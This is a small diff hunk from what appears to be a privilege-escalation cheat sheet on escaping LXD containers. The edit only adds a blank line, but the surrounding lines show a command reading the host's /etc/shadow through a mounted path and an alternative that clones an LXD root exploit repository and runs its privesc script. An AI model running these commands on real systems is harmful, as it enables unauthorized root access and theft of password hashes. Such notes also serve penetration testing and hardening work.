@@ -33,6 +33,7 @@ cat /mnt/host/etc/shadow
 ```
 
 Alternative:
+
 ```bash
 git clone https://gitlab.com/initstring/lxd_root && cd lxd_root
 bash ./lxd_rootv1.sh privesc
